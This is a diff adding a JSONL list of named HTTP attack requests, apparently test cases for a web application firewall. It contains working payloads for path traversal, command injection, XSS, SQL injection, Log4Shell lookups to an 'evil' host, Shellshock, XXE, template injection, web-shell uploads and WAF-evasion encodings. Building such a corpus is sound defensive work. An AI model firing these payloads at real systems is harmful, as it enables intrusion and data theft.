@@ -1,0 +1,81 @@
+{"name": "LFI traversal", "path": "/?file=../../../../etc/passwd"}
+{"name": "LFI encoded traversal", "path": "/?file=%2e%2e%2f%2e%2e%2fetc%2fpasswd"}
+{"name": "LFI absolute", "path": "/?p=/etc/shadow"}
+{"name": "RFI ftp scheme", "path": "/?page=ftp://evil.example.com/x.php"}
+{"name": "RCE semicolon", "path": "/?c=;cat%20/etc/passwd"}
+{"name": "RCE pipe", "path": "/?c=%7Cwhoami"}
+{"name": "RCE subshell", "path": "/?c=$(id)"}
+{"name": "PHP open tag", "path": "/?t=%3C%3Fphp%20system('id')%3B%20%3F%3E"}
+{"name": "PHP wrapper", "path": "/?f=php://input"}
+{"name": "XSS script tag", "path": "/?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"}
+{"name": "XSS img onerror", "path": "/?q=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E"}
+{"name": "XSS svg onload", "path": "/?q=%3Csvg%20onload%3Dalert(1)%3E"}
+{"name": "XSS javascript uri in href", "path": "/?html=%3Ca%20href%3D%22javascript%3Aalert(1)%22%3E"}
+{"name": "XSS attribute break", "path": "/?q=x%22%20onerror%3D%22alert(1)"}
+{"name": "SQLi tautology", "method": "POST", "path": "/post", "body": "var=1234 OR 1=1", "headers": {"Content-Type": "application/x-www-form-urlencoded"}}
+{"name": "SQLi union select", "path": "/?id=1%20UNION%20SELECT%20NULL,NULL--"}
+{"name": "SQLi stacked query", "path": "/?id=1;DROP%20TABLE%20users"}
+{"name": "SQLi time based", "path": "/?id=1%20AND%20SLEEP(5)"}
+{"name": "SQLi boolean blind", "path": "/?id=1'%20AND%20'1'%3D'1"}
+{"name": "SQLi auth bypass tail", "path": "/?id=1'--"}
+{"name": "SQLi auth bypass tail named", "path": "/?user=admin'--"}
+{"name": "Java deserialization marker", "method": "POST", "path": "/post", "body": "data=rO0ABXNyABdqYXZhLnV0aWwu", "headers": {"Content-Type": "application/x-www-form-urlencoded"}}
+{"name": "marker: etc passwd", "path": "/?f=/etc/passwd"}
+{"name": "marker: etc shadow", "path": "/?f=/etc/shadow"}
+{"name": "marker: php open tag", "path": "/?t=%3C%3Fphp"}
+{"name": "marker: log4shell jndi ldap", "path": "/?x=%24%7Bjndi%3Aldap%3A%2F%2Fevil%2Fa%7D"}
+{"name": "marker: log4shell jndi rmi", "path": "/?x=%24%7Bjndi%3Armi%3A%2F%2Fevil%2Fa%7D"}
+{"name": "marker: time based sleep", "path": "/?id=sleep(5)"}
+{"name": "marker: benchmark", "path": "/?id=benchmark(10000000,md5(1))"}
+{"name": "marker: union select", "path": "/?id=1%20union%20select%20password%20from%20users"}
+{"name": "marker: script tag", "path": "/?q=%3Cscript"}
+{"name": "marker: javascript scheme in href", "path": "/?html=%3Ca%20href%3D%22javascript%3Aalert(1)%22%3E"}
+{"name": "marker: shell_exec", "path": "/?c=shell_exec(id)"}
+{"name": "marker: cloud metadata ip", "path": "/?url=http://169.254.169.254/latest/meta-data/"}
+{"name": "marker: php in uploads", "path": "/wp-content/uploads/2026/03/shell.php"}
+{"name": "marker: php in generic upload dir", "path": "/files/avatar.php"}
+{"name": "marker: shell in media dir", "path": "/media/x.sh"}
+{"name": "header: jndi in referer", "headers": {"Referer": "${jndi:ldap://evil/a}"}, "path": "/"}
+{"name": "header: etc passwd in referer", "headers": {"Referer": "http://x/?f=/etc/passwd"}, "path": "/"}
+{"name": "header: etc shadow in x-forwarded-for", "headers": {"X-Forwarded-For": "/etc/shadow"}, "path": "/"}
+{"name": "header: php tag in x-forwarded-for", "headers": {"X-Forwarded-For": "<?php system('id'); ?>"}, "path": "/"}
+{"name": "header: script in referer", "headers": {"Referer": "http://x/?q=<script>alert(1)</script>"}, "path": "/"}
+{"name": "header: node rce in referer", "headers": {"Referer": "http://x/?t=require('child_process').execSync('id')"}, "path": "/"}
+{"name": "javascript: scheme in href attribute", "path": "/?html=%3Ca%20href%3D%22javascript%3Aalert(1)%22%3E"}
+{"name": "javascript: scheme invoking in a param", "path": "/?u=javascript:alert(1)"}
+{"name": "javascript: scheme in a redirect param", "path": "/?next=javascript:void(0)"}
+{"name": "scanner: sqlmap/1.8", "headers": {"User-Agent": "sqlmap/1.8"}, "path": "/"}
+{"name": "scanner: acunetix-wvs", "headers": {"User-Agent": "acunetix-wvs"}, "path": "/"}
+{"name": "json: SQL injection", "headers": {"Content-Type": "application/json"}, "body": "{\"user\":{\"name\":\"x' UNION SELECT password FROM users--\"}}", "method": "POST", "path": "/"}
+{"name": "json: a script tag spelled in escapes", "headers": {"Content-Type": "application/json"}, "body": "{\"bio\":\"\\u003cscript\\u003ealert(1)\\u003c/script\\u003e\"}", "method": "POST", "path": "/"}
+{"name": "json: NoSQL operators at sign-in", "path": "/login", "headers": {"Content-Type": "application/json"}, "body": "{\"user\":{\"$ne\":null},\"password\":{\"$ne\":null}}", "method": "POST"}
+{"name": "json: prototype pollution", "headers": {"Content-Type": "application/json"}, "body": "{\"__proto__\":{\"isAdmin\":true}}", "method": "POST", "path": "/"}
+{"name": "json: sent as text", "headers": {"Content-Type": "text/plain"}, "body": "{\"q\":\"1' UNION SELECT password FROM users--\"}", "method": "POST", "path": "/"}
+{"name": "json: an attack in a name", "headers": {"Content-Type": "application/json"}, "body": "{\"1' UNION SELECT password FROM users--\":1}", "method": "POST", "path": "/"}
+{"name": "xml: external entity", "headers": {"Content-Type": "application/xml"}, "body": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>", "method": "POST", "path": "/"}
+{"name": "upload: a PHP shell", "headers": {"Content-Type": "multipart/form-data; boundary=b"}, "body": "--b\r\nContent-Disposition: form-data; name=\"file\"; filename=\"s.php\"\r\nContent-Type: application/x-php\r\n\r\n<?php system($_GET['c']); ?>\r\n--b--\r\n", "method": "POST", "path": "/"}
+{"name": "upload: a PHP shell named as a picture", "headers": {"Content-Type": "multipart/form-data; boundary=b"}, "body": "--b\r\nContent-Disposition: form-data; name=\"file\"; filename=\"s.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n<?php system($_GET['c']); ?>\r\n--b--\r\n", "method": "POST", "path": "/"}
+{"name": "upload: a JSP shell", "headers": {"Content-Type": "multipart/form-data; boundary=b"}, "body": "--b\r\nContent-Disposition: form-data; name=\"file\"; filename=\"s.jsp\"\r\nContent-Type: text/plain\r\n\r\n<% Runtime.getRuntime().exec(request.getParameter(\"c\")); %>\r\n--b--\r\n", "method": "POST", "path": "/"}
+{"name": "form: NoSQL operators", "path": "/login", "body": "user[$ne]=x&password[$ne]=x", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}}
+{"name": "form: an attack split over repeated names", "path": "/?id=1'+UNION/*&id=*/SELECT+password/*&id=*/FROM+users--"}
+{"name": "template: arithmetic in braces", "path": "/?name=%7B%7B7*7%7D%7D"}
+{"name": "template: a Python object walk", "path": "/?name=%7B%7B''.__class__.__mro__%5B1%5D.__subclasses__()%7D%7D"}
+{"name": "template: Spring expression", "path": "/?name=%24%7BT(java.lang.Runtime).getRuntime().exec('id')%7D"}
+{"name": "ldap: a filter broken out of", "path": "/?user=*)(uid=*))(%7C(uid=*"}
+{"name": "log4shell: nested lookups", "headers": {"User-Agent": "${${lower:j}ndi:${lower:l}dap://evil/a}"}, "path": "/"}
+{"name": "log4shell: in a cookie", "headers": {"Cookie": "sid=${jndi:ldap://evil/a}"}, "path": "/"}
+{"name": "shellshock", "headers": {"User-Agent": "() { :;}; /bin/bash -c 'cat /etc/passwd'"}, "path": "/"}
+{"name": "encoding: twice", "path": "/?file=%252e%252e%252f%252e%252e%252fetc%252fpasswd"}
+{"name": "encoding: overlong UTF-8", "path": "/?file=..%c0%af..%c0%afetc/passwd"}
+{"name": "encoding: %u", "path": "/?q=%u003cscript%u003ealert(1)%u003c/script%u003e"}
+{"name": "encoding: HTML entities", "path": "/?q=%3Ca+href%3D%22%26%23106%3Bavascript:alert(1)%22%3E"}
+{"name": "sql: comments for spaces", "path": "/?id=1'/**/UNION/**/SELECT/**/password/**/FROM/**/users--"}
+{"name": "sql: a versioned comment", "path": "/?id=1'/*!50000UNION*//*!50000SELECT*/password+FROM+users--"}
+{"name": "sql: in a cookie", "headers": {"Cookie": "id=1' UNION SELECT password FROM users--"}, "path": "/"}
+{"name": "sql: in the path", "path": "/items/1'%20UNION%20SELECT%20password%20FROM%20users--"}
+{"name": "crlf: a header added to the answer", "path": "/?next=/%0d%0aSet-Cookie:%20a=1", "known_gap": {"1": "a line break in a parameter is refused from level 2; at level 1 it is left to the backend, whose own server refuses it in a header"}}
+{"name": "preflight: the WAF does not exempt one", "method": "OPTIONS", "path": "/?id=1%20union%20select%20password%20from%20users", "headers": {"Origin": "https://a.example", "Access-Control-Request-Method": "GET"}}
+{"name": "chunked: an attack across two chunks", "headers": {"Content-Type": "application/x-www-form-urlencoded", "Transfer-Encoding": "chunked"}, "body": "a\r\nq=1' UNION\r\n1f\r\n SELECT password FROM users-- aa\r\n0\r\n\r\n", "method": "POST", "path": "/"}
+{"name": "files: a repository's history", "path": "/.git/config"}
+{"name": "files: the environment", "path": "/.env"}
+{"name": "graphql: an attack in an argument", "path": "/graphql", "headers": {"Content-Type": "application/json"}, "body": "{\"query\":\"{user(id:\\\"1' UNION SELECT password FROM users--\\\"){id}}\"}", "method": "POST"}
